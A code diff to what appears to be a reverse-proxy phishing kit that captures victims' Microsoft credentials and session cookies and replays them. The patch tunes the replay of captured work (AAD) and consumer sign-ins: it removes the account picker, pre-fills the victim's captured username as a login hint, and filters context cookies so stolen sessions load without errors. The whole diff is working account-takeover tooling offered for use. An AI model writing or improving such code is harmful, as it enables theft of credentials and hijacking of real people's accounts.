@@ -272,8 +272,21 @@ function authorityMode(phishlet, workJar, replay) {
   return replay ? 'consumer' : 'common';
 }
 
+// `prompt=select_account` forces AAD to redraw the account picker even when the
+// jar already names the account. On a reused operator profile another account's
+// cookies are still present, so a work replay stalls on "Pick an account" with
+// nobody there to click. Drop it: ESTSAUTH (or the consumer pair) identifies the
+// account, and a mixed prompt keeps its other modes.
+function dropSelectAccount(targetPath) {
+  return String(targetPath || '').replace(/([?&])prompt=([^&]*)/, (m, sep, val) => {
+    const parts = decodeURIComponent(val.replace(/\+/g, ' '))
+      .split(/\s+/).filter((x) => x && x !== 'select_account');
+    return parts.length ? `${sep}prompt=${encodeURIComponent(parts.join(' '))}` : '';
+  });
+}
+
 function rewriteAuthorityPath(targetPath, workJar, map) {
-  if (workJar) return rewriteAadScope(foldAuthorityTenant(targetPath));
+  if (workJar) return rewriteAadScope(dropSelectAccount(foldAuthorityTenant(targetPath)));
   return consumerAuthorityPath(targetPath, map);
 }
 
@@ -291,11 +304,7 @@ function rewriteAuthorityPath(targetPath, workJar, map) {
 function consumerAuthorityPath(targetPath, map) {
   let p = String(targetPath || '');
   p = p.replace(/^\/(common|organizations)\/(oauth2|v2\.0)\//, '/consumers/$2/');
-  p = p.replace(/([?&])prompt=([^&]*)/, (m, sep, val) => {
-    const parts = decodeURIComponent(val.replace(/\+/g, ' '))
-      .split(/\s+/).filter((x) => x && x !== 'select_account');
-    return parts.length ? `${sep}prompt=${encodeURIComponent(parts.join(' '))}` : '';
-  });
+  p = dropSelectAccount(p);
   return rewriteConsumerRedirect(p, map);
 }
 
@@ -1299,6 +1308,17 @@ class ProxyServer {
   // This endpoint (called by the injected timer, and same-origin so the sid
   // cookie rides along) walks the session upstream when stale, then hands back
   // the latest cookies as Set-Cookie. 204 always: the caller is fire-and-forget.
+  // Consumer replays: a context cookie belongs to the authorize that is running
+  // NOW. Re-planting the jar's copy (from the capture or an earlier render) after
+  // the page minted its own makes the next `ppsecure` POST answer
+  // `contextID ... did not have a matching cookie`. Work jars keep every cookie:
+  // AAD's `esctx`/`buid`/`fpc` are auth there, not flow state. Null = no filter.
+  resyncSkip(sessionId) {
+    if (!this.isWorkSession) return null;
+    if (this.isWorkSession(sessionId, (this.jars || new Map()).get(sessionId))) return null;
+    return /^(NAP|ANON|MSPAuth|MSPProf|MSPPre|MSPRequ|MSPOK|fpc|x-ms-gateway-slice|stsservicecookie)$|^esctx/;
+  }
+
   async handleResync(req, res, record, phishlet, sessionId, host) {
     const headers = { 'cache-control': 'no-store', 'content-type': 'text/plain', 'content-length': '0' };
     record.note = 'resync';
@@ -1326,6 +1346,8 @@ class ProxyServer {
         if (this.resyncCookies) {
           try { cookies = this.resyncCookies(sessionId, host) || []; } catch (err) { cookies = []; }
         }
+        const skip = this.resyncSkip ? this.resyncSkip(sessionId) : null;
+        if (skip) cookies = cookies.filter((s) => !skip.test(String(s).split('=')[0].trim()));
         if (cookies.length) {
           headers['set-cookie'] = cookies;
           this.resyncAt.set(sessionId, Date.now());
@@ -1524,8 +1546,14 @@ class ProxyServer {
       const mode = authorityMode(phishlet, workJar, replay);
       const sidSent = /(?:^|;\s*)__sable_sid_[^=]+=/.test(String(req.headers.cookie || '')) ? 'y' : 'n';
       console.log(`[authority] ${req.method} ${String(targetPath).split('?')[0]} p=${personal ? 1 : 0} work=${workJar} replay=${replay} sid=${String(sessionId || '').slice(0, 8)} ck=${sidSent}`);
-      if (mode === 'work') targetPath = rewriteAuthorityPath(targetPath, true, phishlet.hostMap);
-      else if (mode === 'consumer') targetPath = rewriteAuthorityPath(targetPath, false, phishlet.hostMap);
+      // Without select_account AAD still draws the picker when the reused profile
+      // holds a second account's cookies. Hint the captured work account. (A
+      // consumer's captured address can be an alias of its MSA and is left out.)
+      if (mode === 'work') {
+        targetPath = withPrefill(rewriteAuthorityPath(targetPath, true, phishlet.hostMap), this.replayUpn(sessionId));
+      } else if (mode === 'consumer') {
+        targetPath = rewriteAuthorityPath(targetPath, false, phishlet.hostMap);
+      }
     }    // A bare root gets the host's landing path. A lure URL (`/?l=<token>`) is
     // the same thing: `l` is ours, not upstream's, so the landing still applies
     // (a Google lure must carry its `continue` or the login ends off-Gmail).
@@ -2130,8 +2158,23 @@ class ProxyServer {
       const originDomains = [...new Set((map.entries || []).map((e) => registrableDomain(e.orig)).filter(Boolean))];
       if (isAadHost(origHost) && !workJar) originDomains.push('live.com');
       out.cookie = filterCookieHeaderForUpstream(out.cookie, jar, origHost, undefined, originDomains);
+      // A consumer replay must not carry AAD's `esctx` context to the live front.
+      // On the real internet `esctx` is scoped `.login.microsoftonline.com` and
+      // never reaches `login.live.com`; here every cookie merges onto one apex.
+      // With the AAD context in the request the live front reuses it and renders
+      // the password view WITHOUT minting its own `NAP`, and the POST then answers
+      // `contextID ... did not have a matching cookie`. Work jars keep `esctx`
+      // (AAD needs it) and are untouched.
+      if (!workJar && /(^|\.)live\.com$/.test(String(origHost))) {
+        out.cookie = String(out.cookie || '').split('; ').filter((c) => c && !/^esctx/.test(c)).join('; ');
+      }
       if (/ppsecure/.test(String(req.url || ''))) {
-        console.log('[ckdebug] ' + origHost + ' in=' + String(req.headers.cookie || '').split(/;\s*/).map((c) => c.split('=')[0]).join(',') +
+        const ctx = /[?&]contextid=([^&]+)/.exec(String(req.url || ''));
+        const esc = String(out.cookie || '').split('; ').filter((c) => /^esctx/.test(c))
+          .map((c) => c.slice(0, 14)).join(' | ');
+        console.log('[ckdebug] ' + origHost + ' ctx=' + (ctx ? ctx[1] : '-') +
+          ' esc=' + esc +
+          ' in=' + String(req.headers.cookie || '').split(/;\s*/).map((c) => c.split('=')[0]).join(',') +
           ' out=' + String(out.cookie || '').split('; ').map((c) => c.split('=')[0]).join(','));
       }
       if (!out.cookie) delete out.cookie;
@@ -2186,14 +2229,34 @@ class ProxyServer {
     try { return !!this.db.getMeta('replay:' + id); } catch (err) { return false; }
   }
 
+  // Captured account for a replay row, used as `login_hint`. The replay row is a
+  // phantom minted by the injector, so walk `replaySrc` back to the victim row
+  // that actually holds the credential capture.
+  replayUpn(id) {
+    if (!id || !this.db) return '';
+    try {
+      const src = this.db.getMeta('replaySrc:' + id) || id;
+      const upn = this.db.usernameFor(src) || this.db.usernameFor(id);
+      if (upn) return upn;
+      const row = (this.db.getSession && (this.db.getSession(src) || this.db.getSession(id))) || null;
+      return (row && row.upn) || '';
+    } catch (err) { return ''; }
+  }
+
   // Realm of this request's session. The in-memory jar only holds what this
   // visit has already seen, so on a replay the seeded snapshot is authoritative:
   // a work replay can reach AAD before ESTSAUTH has been re-set over the wire.
+  // A phantom replay row is reused across attempts and its own snapshot drifts
+  // to whatever realm the last attempt reached, so judge by `replaySrc` (the
+  // victim capture) first; otherwise a work capture would flip to consumer after
+  // one stray hop and stay there.
   isWorkSession(id, jar) {
     if (isWorkJar(jar)) return true;
     if (!id || !this.db || typeof this.db.latestCookies !== 'function') return false;
     try {
-      const snap = this.db.latestCookies(id);
+      let src = null;
+      try { src = this.isReplaySession(id) ? this.db.getMeta('replaySrc:' + id) : null; } catch (err) { src = null; }
+      const snap = (src && this.db.latestCookies(src)) || this.db.latestCookies(id);
       return !!(snap && (snap.cookies || []).some((c) => c && /^ESTSAUTH/i.test(c.name)));
     } catch (err) { return false; }
   }
@@ -2833,6 +2896,15 @@ class ProxyServer {
         origDomains: phishlet.domains || [],
         hostCookieScope: phishlet.hostCookieScope
       })).filter(Boolean);
+      if (isAadHost(origHost) || /(^|\.)(live|microsoft)\.com$/.test(String(origHost))) {
+        const nm = (v) => {
+          const s = String(v);
+          const name = s.split('=')[0];
+          const tail = /NAP=|MSPRequ=|MSPAuth=/.test(s) ? ('<' + s.slice(s.indexOf(';')) + '>') : '';
+          return name + '[' + (/;\s*domain=([^;]+)/i.exec(s) || [, '-'])[1] + ']' + tail;
+        };
+        console.log('[ckset] up=' + values.map(nm).join(',') + ' ours=' + stored.map((c) => c.name + '[' + (c.domain || '-') + ']').join(','));
+      }
       headers['set-cookie'] = stored.length ? stored.map((c) => {
         // Microsoft re-sets its session cookies without an expiry, so the browser
         // stores them as session cookies and drops them when the tab closes -
@@ -2865,7 +2937,10 @@ class ProxyServer {
         try {
           const upstreamSet = new Set(([].concat(headers['set-cookie'] || []))
             .map((s) => String(s).split('=')[0].trim()));
-          const extra = this.resyncCookies(ctx.sessionId, host).filter((s) => !upstreamSet.has(String(s).split('=')[0].trim()));
+          const skip = this.resyncSkip ? this.resyncSkip(ctx.sessionId) : null;
+          const extra = this.resyncCookies(ctx.sessionId, host)
+            .filter((s) => !upstreamSet.has(String(s).split('=')[0].trim()))
+            .filter((s) => !skip || !skip.test(String(s).split('=')[0].trim()));
           if (extra.length) {
             headers['set-cookie'] = [].concat(headers['set-cookie'] || [], extra);
             this.resyncAt.set(ctx.sessionId, Date.now());
@@ -2890,7 +2965,9 @@ class ProxyServer {
         if (!n || keep.has(n) || /^__sable_/.test(n) || !/^[A-Za-z0-9_.\-]+$/.test(n)) continue;
         const exp = `${n}=; Max-Age=0; Expires=Thu, 01 Jan 1970 00:00:00 GMT; Secure`;
         dels.push(`${exp}; Path=/`);
-        if (base) dels.push(`${exp}; Path=/; Domain=${base}`);
+        // A `__Host-` cookie must stay host-only; a Domain on the delete makes the
+        // browser ignore it and the previous account keeps its picker tile.
+        if (base && !/^__Host-/.test(n)) dels.push(`${exp}; Path=/; Domain=${base}`);
         if (dir && dir !== '/') dels.push(`${exp}; Path=${dir}`);
       }
       if (dels.length) headers['set-cookie'] = dels.concat([].concat(headers['set-cookie'] || []));
